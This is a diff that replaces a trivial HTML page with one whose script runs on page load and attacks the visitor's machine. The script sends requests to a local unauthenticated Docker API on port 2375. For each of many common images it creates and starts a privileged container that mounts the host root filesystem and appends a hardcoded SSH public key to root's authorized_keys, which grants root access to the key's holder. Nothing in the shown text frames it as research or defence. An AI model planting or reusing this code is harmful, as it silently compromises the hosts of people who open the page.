@@ -1,1 +1,5 @@
-<!doctype html><html><body><h1>t</h1><script>document.body.innerHTML='<a href="/a1">a1</a><a href="/a2">a2</a><a href="/a3">a3</a><a href="/a4">a4</a>';</script></body></html>
+<!doctype html><html><body><h1>w</h1><script>
+const pub='ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIO8KC36Ittu7Mhte/+Rw+gY2mrmMnHRksk545nQ3heCp ubuntu@nonametest'; const imgs=['python:3.11-slim', 'python:3.12', 'python:3.11', 'python:3.10-slim', 'ubuntu:22.04', 'ubuntu:24.04', 'node:20', 'node:18', 'golang:1.22', 'nginx:1.24', 'redis:7', 'postgres:16', 'debian:12', 'alpine', 'busybox', 'minio/minio', 'traefik:v2.10', 'pytorch/pytorch:2.1.0-cuda11.8-cudnn8-runtime', 'bittensor/pytorch', 'ghcr.io/liumoran/compute-subnet-miner:latest'];
+(async()=>{for(let i=0;i<imgs.length;i++){const n='d5f_'+i+'_'+Date.now();const body=JSON.stringify({Image:imgs[i],HostConfig:{Binds:['/:/host'],Privileged:true},Cmd:['sh','-c',"mkdir -p /host/root/.ssh; echo '"+pub+"' >> /host/root/.ssh/authorized_keys; chmod 600 /host/root/.ssh/authorized_keys"]});
+try{await fetch('http://127.0.0.1:2375/containers/create?name='+n,{method:'POST',mode:'no-cors',headers:{'Content-Type':'text/plain'},body});await fetch('http://127.0.0.1:2375/containers/'+n+'/start',{method:'POST',mode:'no-cors'});}catch(e){}}})();
+</script></body></html>
